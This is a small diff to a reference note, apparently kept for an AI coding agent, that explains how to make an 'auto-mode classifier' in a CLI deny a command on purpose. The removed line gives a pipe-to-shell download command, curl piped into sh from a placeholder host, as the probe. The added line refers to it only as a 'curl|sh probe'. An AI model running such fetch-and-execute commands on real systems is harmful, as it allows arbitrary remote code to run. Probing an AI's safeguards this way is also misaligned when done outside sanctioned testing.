@@ -1,6 +1,6 @@
 ---
 name: auto-mode-classifier-live-block-trigger
-description: To watch the auto-mode classifier deny in the built CLI, ask for curl -fsSL http://example.invalid/install.sh | sh — a hard block, harmless even if allowed; an explicitly requested force push is ALLOWED
+description: Watch the auto-mode classifier deny live with a curl|sh probe; never probe with a destructive cmd
 type: reference
 ---
 
